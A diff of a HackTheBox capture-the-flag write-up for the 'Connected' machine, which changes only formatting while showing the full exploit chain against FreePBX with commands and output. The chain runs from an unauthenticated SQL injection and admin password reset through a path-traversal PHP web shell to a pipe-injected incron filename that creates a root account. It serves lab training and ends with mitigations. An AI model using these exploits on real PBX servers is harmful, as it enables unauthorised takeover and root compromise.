@@ -1,4 +1,4 @@
-# HackTheBox Connected By Syntropy Security
+# Connected
 
 **Target:** `10.129.245.100` | **Attacker:** `10.10.17.155` | **Hostname:** `connected.htb` | **OS:** Linux (CentOS 7)
 
@@ -51,7 +51,7 @@ I started with a full TCP sweep of `10.129.245.100`, which took a little over fo
 nmap --privileged -Pn -p- -T4 -oA recon/nmap_all $IP
 ```
 
-```text
+```
 PORT    STATE SERVICE
 22/tcp  open  ssh
 80/tcp  open  http
@@ -64,7 +64,7 @@ Not shown, 65532 filtered ports. Three services is a small surface, but the bann
 curl -sI http://connected.htb/ | head -n 8
 ```
 
-```text
+```
 HTTP/1.1 302 Found
 Server: Apache/2.4.6 (CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16
 Location: /admin
@@ -78,16 +78,16 @@ curl -skI https://connected.htb/admin | head -n 3
 curl -sk https://connected.htb/admin/ | grep -o 'load_version=[0-9.]*' | head -n 1
 ```
 
-```text
+```
 HTTP/1.1 301 Moved Permanently
 Location: https://connected.htb/admin/
 
 load_version=16.0.40.7
 ```
 
-![Nmap full port scan, server banner, and FreePBX version](images/01_recon_ports.png)
+![Nmap full port scan, server banner, and FreePBX version](../.gitbook/assets/01_recon_ports.png)
 
-*Terminal: the three open ports, the CentOS 7 and PHP 7.4.16 server banner, and the FreePBX 16.0.40.7 asset version.*
+_Terminal: the three open ports, the CentOS 7 and PHP 7.4.16 server banner, and the FreePBX 16.0.40.7 asset version._
 
 > **Note:** HTB issues a fresh address per deployment, so `10.129.245.100` is the address this run was performed against. Substitute your own instance value in every command below.
 
@@ -112,7 +112,7 @@ The first request to that router does not get far:
 curl -sk "https://connected.htb/admin/ajax.php?module=endpoint&command=model&template=x&model=model&brand=abc"
 ```
 
-```text
+```
 {"error":"ajaxRequest declined - Referrer"}
 ```
 
@@ -123,7 +123,7 @@ curl -sk -H "Referer: https://connected.htb/admin/config.php" \
   "https://connected.htb/admin/ajax.php?module=endpoint&command=model&template=x&model=model&brand=abc"
 ```
 
-```text
+```
 {"error":"Not Authenticated"}
 ```
 
@@ -131,7 +131,7 @@ That response is the useful one. The router answered with an authentication comp
 
 There is also a module-naming trap here. Passing the short name `endpoint` fails outright, and the router explains why:
 
-```text
+```
 Attempted to load Endpoint\ajax with a hint of
 /var/www/html/admin/modules/endpoint\ajax/Endpoint\ajax.class.php and it didn't exist
 ```
@@ -171,18 +171,18 @@ EOF
 python3 sqli_confirm.py
 ```
 
-```text
+```
 500 {"error":{"type":"Exception","message":"SQLSTATE[HY000]: General error: 1105
 XPATH syntax error: '~freepbxuser@localhost~'::","file":"\/var\/www\/html\/admin\/libraries\/utility.functions.php","line":123}}
 ```
 
-![Ajax router referrer rejection and EXTRACTVALUE error leaking the database user](images/02_sqli_confirm.png)
+![Ajax router referrer rejection and EXTRACTVALUE error leaking the database user](../.gitbook/assets/02_sqli_confirm.png)
 
-*Terminal: the router rejects a bare request with ajaxRequest declined - Referrer, then the brand probe surfaces freepbxuser@localhost through an EXTRACTVALUE error.*
+_Terminal: the router rejects a bare request with ajaxRequest declined - Referrer, then the brand probe surfaces freepbxuser@localhost through an EXTRACTVALUE error._
 
 The error discloses the database account, `freepbxuser@localhost`, and confirms the parameter reaches the query with no authentication in front of it. The handler is an INSERT-select style model write, and the MySQL driver used by FreePBX accepts stacked statements, so the injection is not limited to a single SELECT. That opens the `ampusers` table, which holds the FreePBX administrator accounts. Enumerating its columns through the same error channel shows the credential column:
 
-```text
+```
 ~username,email,extension,passwo
 ```
 
@@ -223,14 +223,14 @@ python3 sqli_reset.py
 
 The UPDATE returns the same `utility.functions.php` exception path, which means the statement executed and the handler then choked on the boolean result of the stacked query:
 
-```text
+```
 500 {"error":{"type":"Whoops\\Exception\\ErrorException","message":"Trying to access array
 offset on value of type bool","file":"\/var\/www\/html\/admin\/modules\/endpoint\/views\/model.php","line":144}}
 ```
 
 Reading the row back confirms the write landed:
 
-```text
+```
 500 ... XPATH syntax error: '~admin:a0b93c6b7b5962b0ccc7355a4'
 ```
 
@@ -240,13 +240,13 @@ The stored hash now begins `a0b93c6b7b5962b0ccc7355a4`, which is the SHA1 of `Pw
 printf 'Pwn3d2026!' | sha1sum
 ```
 
-```text
+```
 a0b93c6b7b5962b0ccc7355a490a04d8c019192c  -
 ```
 
-![Stacked UPDATE response and SHA1 verification of the new password](images/03_sqli_reset.png)
+![Stacked UPDATE response and SHA1 verification of the new password](../.gitbook/assets/03_sqli_reset.png)
 
-*Terminal: the stacked UPDATE returns a handler error while the read-back shows the new SHA1, which matches the sha1sum of the chosen password.*
+_Terminal: the stacked UPDATE returns a handler error while the read-back shows the new SHA1, which matches the sha1sum of the chosen password._
 
 The administrator password has been replaced without ever authenticating.
 
@@ -262,14 +262,14 @@ curl -sk -c cookies.txt -b cookies.txt -L --max-time 90 \
 grep -c loginform login.html
 ```
 
-```text
+```
 status=200
 0
 ```
 
-![Authenticated FreePBX console login with no login form returned](images/04_admin_login.png)
+![Authenticated FreePBX console login with no login form returned](../.gitbook/assets/04_admin_login.png)
 
-*Terminal: the admin POST returns status=200 with zero occurrences of loginform in the response, confirming an authenticated session.*
+_Terminal: the admin POST returns status=200 with zero occurrences of loginform in the response, confirming an authenticated session._
 
 A `loginform` count of zero means the response is the authenticated interface rather than the sign-in page.
 
@@ -318,7 +318,7 @@ EOF
 python3 upload_shell.py
 ```
 
-```text
+```
 500 {"error":{"type":"Whoops\\Exception\\ErrorException","message":"unlink(\/tftpboot\/customfw\/..\/..\/..\/var\/www\/html\/xttrqdvw\/avshvyvc.php0): No such file or directory","file":"\/var\/www\/html\/admin\/modules\/endpoint\/EndpointCustomFw.class.php","line":166}}
 
 shell: https://connected.htb/xttrqdvw/avshvyvc.php
@@ -333,13 +333,13 @@ curl -sk --get --data-urlencode 'cmd=id' \
   'https://connected.htb/xttrqdvw/avshvyvc.php'
 ```
 
-```text
+```
 uid=999(asterisk) gid=1000(asterisk) groups=1000(asterisk)
 ```
 
-![Firmware upload traversal error and web shell running as asterisk](images/05_upload_webshell.png)
+![Firmware upload traversal error and web shell running as asterisk](../.gitbook/assets/05_upload_webshell.png)
 
-*Terminal: the upload answers HTTP 500 while the traversal path appears verbatim in the error, and the dropped shell returns uid=999(asterisk).*
+_Terminal: the upload answers HTTP 500 while the traversal path appears verbatim in the error, and the dropped shell returns uid=999(asterisk)._
 
 A web shell as the `asterisk` account, which is the account the whole PBX runs under. The Endpoint Manager's self-reported version is easy to read from here for the record:
 
@@ -347,7 +347,7 @@ A web shell as the `asterisk` account, which is the account the whole PBX runs u
 ws 'fwconsole ma list 2>/dev/null | grep -i endpoint'
 ```
 
-```text
+```
 | endpoint | 16.0.86.6 | Enabled | Commercial | Sangoma |
 ```
 
@@ -367,7 +367,7 @@ A web shell as the PBX service account is interesting because the commercial `sy
 ws 'cat /etc/incron.d/*'
 ```
 
-```text
+```
 /var/spool/asterisk/sysadmin/vpnget IN_CLOSE_WRITE /usr/sbin/sysadmin_openvpn -d
 /var/spool/asterisk/sysadmin/intrusion_detection_stop IN_CLOSE_WRITE /etc/init.d/fail2ban stop
 /var/spool/asterisk/sysadmin/update_system_cron IN_CLOSE_WRITE /usr/sbin/sysadmin_update_set_cron
@@ -386,13 +386,13 @@ The last line is the one that matters. Every file modification inside `/var/spoo
 ws 'ls -ld /var/spool/asterisk/incron'
 ```
 
-```text
+```
 drwxrwxr-x. 2 asterisk asterisk 6 Nov 30  2025 /var/spool/asterisk/incron
 ```
 
-![incron rules, spool directory permissions, and endpoint module version](images/06_incron_rules.png)
+![incron rules, spool directory permissions, and endpoint module version](../.gitbook/assets/06_incron_rules.png)
 
-*Terminal: the incron rule that runs sysadmin_manager for the spool directory, the directory's asterisk ownership, and the endpoint module version.*
+_Terminal: the incron rule that runs sysadmin\_manager for the spool directory, the directory's asterisk ownership, and the endpoint module version._
 
 The directory is owned by `asterisk:asterisk` with group write, and the web shell already runs as `asterisk`, so any filename written there becomes the argument to a root-run program. That is the whole primitive, and the only question left is what `sysadmin_manager` does with the argument. It is a 209-line PHP script, deliberately left unencoded (its own header says so) to help security research.
 
@@ -402,7 +402,7 @@ Tracing the argument handling:
 ws 'grep -nE "preg_match|argv|system|exec" /usr/bin/sysadmin_manager'
 ```
 
-```text
+```
 59:if (!isset($argv[1])) {
 64:if ($argv[1] == "--local") {
 65:    $request = $argv[2];
@@ -415,9 +415,9 @@ ws 'grep -nE "preg_match|argv|system|exec" /usr/bin/sysadmin_manager'
 197:    syslog(LOG_ERR, "Detected invalid char in params...");
 ```
 
-![sysadmin_manager parameter denylist and the running incron daemon](images/07_sysadmin_manager.png)
+![sysadmin\_manager parameter denylist and the running incron daemon](../.gitbook/assets/07_sysadmin_manager.png)
 
-*Terminal: the hook service's filename parser and its parameter denylist, which lists the backtick, quotes, the dollar sign, redirection, and the ampersand but not the pipe, alongside the root-run incron daemon.*
+_Terminal: the hook service's filename parser and its parameter denylist, which lists the backtick, quotes, the dollar sign, redirection, and the ampersand but not the pipe, alongside the root-run incron daemon._
 
 The filename is parsed against `^([\w_]+)\.([\w-]+)(?:\.(.+))?$`, which splits it into a module, a hook, and an optional parameter list. So `core.logrotate.x` is read as module `core`, hook `logrotate`, params `x`. The script then checks that the module carries a valid GPG signature, that the signature is from a whitelisted key, and that the hook file's SHA256 matches the signature file, before it executes the hook.
 
@@ -447,7 +447,7 @@ ws 'grep -c "hooks/logrotate" /var/www/html/admin/modules/core/module.sig'
 ws 'ps -ef | grep incron | grep -v grep'
 ```
 
-```text
+```
 -rwxr-xr-x. 1 asterisk asterisk 670 Nov  2  2023 /var/www/html/admin/modules/core/hooks/logrotate
 1
 root 761 1 0 21:03 ? 00:00:00 /usr/sbin/incrond
@@ -459,7 +459,7 @@ root 761 1 0 21:03 ? 00:00:00 /usr/sbin/incrond
 
 The payload is the filename itself. A file called `core.logrotate.x|useradd -o -u 0 -g 0 -M pwned` parses as module `core`, hook `logrotate`, params `x|useradd -o -u 0 -g 0 -M pwned`. The params survive both `preg_match` checks (`|` is not in the denylist), and the script runs:
 
-```text
+```
 /etc/.../core/hooks/logrotate x|useradd -o -u 0 -g 0 -M pwned
 ```
 
@@ -471,7 +471,7 @@ sleep 3
 ws 'grep pwned /etc/passwd'
 ```
 
-```text
+```
 pwned:x:0:0::/home/pwned:/bin/bash
 ```
 
@@ -483,13 +483,13 @@ sleep 3
 ws 'id pwned'
 ```
 
-```text
+```
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-![uid-0 account created through the incron filename injection](images/08_uid0_user.png)
+![uid-0 account created through the incron filename injection](../.gitbook/assets/08_uid0_user.png)
 
-*Terminal: the two trigger files create pwned with uid 0 and gid 0 and then set its password, confirmed by id.*
+_Terminal: the two trigger files create pwned with uid 0 and gid 0 and then set its password, confirmed by id._
 
 > **Note:** A `grep pwned /etc/shadow` through the web shell returns nothing, because the shell runs as `asterisk` and cannot read `/etc/shadow`. The password write has to be confirmed from an account that can read the file, which is the next step.
 
@@ -505,7 +505,7 @@ sshpass -p 'Pwn3d2026!' ssh -o StrictHostKeyChecking=no \
   pwned@connected.htb 'id; cat /root/root.txt'
 ```
 
-```text
+```
 uid=0(root) gid=0(root) groups=0(root)
 <ROOT_FLAG_REDACTED>
 ```
@@ -517,14 +517,14 @@ sshpass -p 'Pwn3d2026!' ssh -o StrictHostKeyChecking=no \
   pwned@connected.htb 'grep pwned /etc/shadow; cat /home/asterisk/user.txt'
 ```
 
-```text
+```
 pwned:$1$Sw7l//kk$mivn0Gt.kXT32D0tFZ96e.:20819:0:99999:7:::
 <USER_FLAG_REDACTED>
 ```
 
-![Root SSH session reading both flags](images/09_root_flags.png)
+![Root SSH session reading both flags](../.gitbook/assets/09_root_flags.png)
 
-*Terminal: the uid-0 account authenticates over SSH and reads the root and user flags, both redacted.*
+_Terminal: the uid-0 account authenticates over SSH and reads the root and user flags, both redacted._
 
 The `$1$` prefix on that hash is the crypt(3) MD5 scheme, and the account is a real root account rather than a shared session, so `id` reports `uid=0(root)` without any elevation step. Both flags are collected.
 
@@ -544,18 +544,18 @@ The `sysadmin_manager` script is the clearest example of the whole engagement. I
 
 ## 9. Defensive Takeaways
 
-| Weakness | Mitigation |
-|---|---|
-| The `/admin/ajax.php` router gates dispatch on a `Referer` header and runs module handlers before the session check | Enforce authentication before dispatch, and treat a referrer header as a client-side hint rather than an access control |
-| The Endpoint Manager `model` command concatenates the `brand` parameter into SQL and the driver accepts stacked statements | Parameterise every query, disable multi-statement execution in the database driver, and run the application database account without DDL or write rights to authentication tables |
-| FreePBX stores `ampusers.password_sha1` as an unsalted SHA1 hash that any SQL write can replace | Migrate to a memory-hard password hash (bcrypt, Argon2id), and restrict write access to the authentication table to the application's own credential workflow |
-| The `upload_cust_fw` handler builds its destination from the unsanitised `fwbrand` field | Resolve upload destinations against a fixed staging root, reject any path containing `..` or an absolute prefix, and generate the stored filename server-side |
-| The web root is writable by the PBX service account, so an uploaded `.php` file executes | Store uploads outside the document root, serve them through a non-executing handler, and disable PHP execution in any writable directory |
-| `/var/spool/asterisk/incron` is group-writable by `asterisk`, the same account that runs the web application | Restrict the spool directory to the incron daemon and a dedicated hook account, and grant the web user no write path to it |
-| `sysadmin_manager` screens hook parameters with a denylist that covers quotes, the dollar sign, redirection, and command chaining but omits the pipe, then interpolates them into `system()` | Validate parameters with an allowlist of known values per hook, and never pass attacker-influenced data through a shell; use `escapeshellarg()` or an argv-style call |
-| A hook filename is treated as a parameter even though the filename is attacker-chosen, and the signature check authenticates the module rather than the caller | Separate the hook identity from caller-supplied data, pass parameters through a typed channel, and audit who can write to the trigger directory |
-| The uid-0 `pwned` account created by the pipeline can log in over SSH with a password | Prohibit password authentication for uid-0 accounts, and monitor `useradd`, `chpasswd`, and `/etc/passwd` and `/etc/shadow` changes for accounts that are not part of an approved provisioning workflow |
+| Weakness                                                                                                                                                                                     | Mitigation                                                                                                                                                                                              |
+| -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| The `/admin/ajax.php` router gates dispatch on a `Referer` header and runs module handlers before the session check                                                                          | Enforce authentication before dispatch, and treat a referrer header as a client-side hint rather than an access control                                                                                 |
+| The Endpoint Manager `model` command concatenates the `brand` parameter into SQL and the driver accepts stacked statements                                                                   | Parameterise every query, disable multi-statement execution in the database driver, and run the application database account without DDL or write rights to authentication tables                       |
+| FreePBX stores `ampusers.password_sha1` as an unsalted SHA1 hash that any SQL write can replace                                                                                              | Migrate to a memory-hard password hash (bcrypt, Argon2id), and restrict write access to the authentication table to the application's own credential workflow                                           |
+| The `upload_cust_fw` handler builds its destination from the unsanitised `fwbrand` field                                                                                                     | Resolve upload destinations against a fixed staging root, reject any path containing `..` or an absolute prefix, and generate the stored filename server-side                                           |
+| The web root is writable by the PBX service account, so an uploaded `.php` file executes                                                                                                     | Store uploads outside the document root, serve them through a non-executing handler, and disable PHP execution in any writable directory                                                                |
+| `/var/spool/asterisk/incron` is group-writable by `asterisk`, the same account that runs the web application                                                                                 | Restrict the spool directory to the incron daemon and a dedicated hook account, and grant the web user no write path to it                                                                              |
+| `sysadmin_manager` screens hook parameters with a denylist that covers quotes, the dollar sign, redirection, and command chaining but omits the pipe, then interpolates them into `system()` | Validate parameters with an allowlist of known values per hook, and never pass attacker-influenced data through a shell; use `escapeshellarg()` or an argv-style call                                   |
+| A hook filename is treated as a parameter even though the filename is attacker-chosen, and the signature check authenticates the module rather than the caller                               | Separate the hook identity from caller-supplied data, pass parameters through a typed channel, and audit who can write to the trigger directory                                                         |
+| The uid-0 `pwned` account created by the pipeline can log in over SSH with a password                                                                                                        | Prohibit password authentication for uid-0 accounts, and monitor `useradd`, `chpasswd`, and `/etc/passwd` and `/etc/shadow` changes for accounts that are not part of an approved provisioning workflow |
 
----
+***
 
-*Syntropy Security Field Manual*
+_Syntropy Security Field Manual_
